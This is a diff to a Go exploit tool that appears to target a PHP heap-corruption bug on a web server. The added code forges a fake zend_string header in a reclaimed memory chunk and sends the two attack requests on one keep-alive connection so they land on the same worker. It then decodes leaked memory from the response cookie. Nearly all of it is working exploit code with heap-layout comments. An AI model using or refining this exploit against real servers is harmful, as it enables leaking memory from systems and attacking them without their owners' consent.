@@ -59,9 +59,11 @@ type config struct {
 	bBB1    int   // BB1 value length (0 disables)
 	bBF     int   // BF value length (0 disables)
 	bForge  int   // forged length for the page-511 variant
+	bHdr    int   // 1 = write gc+h+len, 0 = write only the length
 	dump    string
 	check   bool
 	bDo     string // which B variant: none, forge, shift
+	single  bool   // send A and B on one keep-alive connection
 }
 
 func padName(prefix string, i, n int) string {
@@ -131,11 +133,25 @@ func buildA(c config, boundary string) string {
 func buildB(c config, boundary string) string {
 	var b strings.Builder
 	val := strings.Repeat("V", c.bVL)
+	// The reclaimed chunk is read as a zend_string: gc at -24, h at -16, len at
+	// -8 relative to its data, so patch the whole 24-byte header, not just len.
 	if c.bValOff > 0 && c.bValLen > 0 && c.bValOff+8 <= len(val) {
 		raw := []byte(val)
-		l := uint64(c.bValLen)
-		for k := 0; k < 8; k++ {
-			raw[c.bValOff+k] = byte(l >> (8 * k))
+		put := func(o int, v uint64) {
+			for k := 0; k < 8 && o+k < len(raw); k++ {
+				raw[o+k] = byte(v >> (8 * k))
+			}
+		}
+		if c.bHdr == 0 {
+			put(c.bValOff, uint64(c.bValLen))
+		} else {
+			if c.bValOff >= 24 {
+				put(c.bValOff-24, 0x4141414141414141) // gc: refcount 1 + flags
+			}
+			if c.bValOff >= 16 {
+				put(c.bValOff-16, 0) // h: precomputed hash, 0 = lazy
+			}
+			put(c.bValOff, uint64(c.bValLen))
 		}
 		if c.bValOff+8 < len(raw) {
 			raw[c.bValOff+8] = 'V'
@@ -209,9 +225,11 @@ func main() {
 	flag.IntVar(&c.bBB1, "bbb1", 0, "B: BB1 value length (1048551)")
 	flag.IntVar(&c.bBF, "bbf", 0, "B: BF value length (1041384)")
 	flag.IntVar(&c.bForge, "bforge", 4000, "B: forged length for the BB1/BF variant")
+	flag.IntVar(&c.bHdr, "bhdr", 1, "B: 1 = patch gc+h+len, 0 = patch only len")
 	flag.StringVar(&c.dump, "dump", "", "write B response here")
 	flag.BoolVar(&c.check, "check", false, "GET before and after B to show the worker survived")
 	flag.StringVar(&c.bDo, "b", "none", "B variant: none, forge, shift")
+	flag.BoolVar(&c.single, "single", false, "send A and B on one keep-alive connection")
 	flag.Parse()
 
 	switch c.bDo {
@@ -235,6 +253,10 @@ func main() {
 	for i := 0; i < c.aPhnum; i++ {
 		h, _ := exchange(c, "GET "+c.path+" HTTP/1.1\r\nHost: x\r\nConnection: close\r\n\r\n")
 		_ = h
+	}
+	if c.single {
+		pair(c, boundary)
+		return
 	}
 	h1, b1 := exchange(c, request(buildA(c, boundary), boundary, c.path))
 	fmt.Printf("A %s bytes=%d warns=%d cookie=%d\n", statusLine(h1), len(h1)+len(b1),
@@ -264,6 +286,60 @@ func main() {
 			_ = os.WriteFile(c.dump, []byte(h2+"\r\n\r\n"+b2), 0o644)
 		}
 	}
+}
+
+// pair sends A and B on one keep-alive connection, which pins both requests to
+// the same prefork worker on a multi-worker target. If A's reply closes the
+// socket, B is retried on a fresh connection.
+func pair(c config, boundary string) {
+	conn, err := dial(c)
+	if err != nil {
+		fmt.Println("dial:", err)
+		return
+	}
+	defer conn.Close()
+	br := bufio.NewReaderSize(conn, 1<<20)
+	h1, b1 := roundTrip(conn, br, c, request(buildA(c, boundary), boundary, c.path))
+	fmt.Printf("A %s bytes=%d warns=%d cookie=%d\n", statusLine(h1), len(h1)+len(b1),
+		strings.Count(b1, "Warning"), len(cookieOf(h1)))
+	if c.bDo == "none" {
+		return
+	}
+	h2, b2 := roundTrip(conn, br, c, request(buildB(c, boundary), boundary, c.path))
+	if statusLine(h2) == "" {
+		h2, b2 = exchange(c, request(buildB(c, boundary), boundary, c.path))
+	}
+	ck := cookieOf(h2)
+	dec, _ := url.QueryUnescape(ck)
+	fmt.Printf("B %s bytes=%d warns=%d cookie=%d decoded=%d\n", statusLine(h2), len(h2)+len(b2),
+		strings.Count(b2, "Warning"), len(ck), len(dec))
+	if len(dec) > 32 {
+		fmt.Printf("head %q\n", dec[:min(160, len(dec))])
+		fmt.Printf("tail %q\n", dec[max(0, len(dec)-80):])
+	}
+	if c.dump != "" {
+		_ = os.WriteFile(c.dump, []byte(h2+"\r\n\r\n"+b2), 0o644)
+	}
+}
+
+// roundTrip writes req and reads the reply on an existing connection, reading
+// concurrently so a multi-gigabyte body does not deadlock against a slow reader.
+func roundTrip(conn net.Conn, br *bufio.Reader, c config, req string) (string, string) {
+	_ = conn.SetDeadline(time.Now().Add(2 * c.timeout))
+	type res struct {
+		h, b string
+	}
+	ch := make(chan res, 1)
+	go func() {
+		h, b := readResp(conn, br, c.timeout)
+		ch <- res{h, b}
+	}()
+	if _, err := io.WriteString(conn, req); err != nil {
+		r := <-ch
+		return r.h + " (write: " + err.Error() + ")", r.b
+	}
+	r := <-ch
+	return r.h, r.b
 }
 
 // exchange uses one connection per request: the OOM reply is HTTP/1.0 and
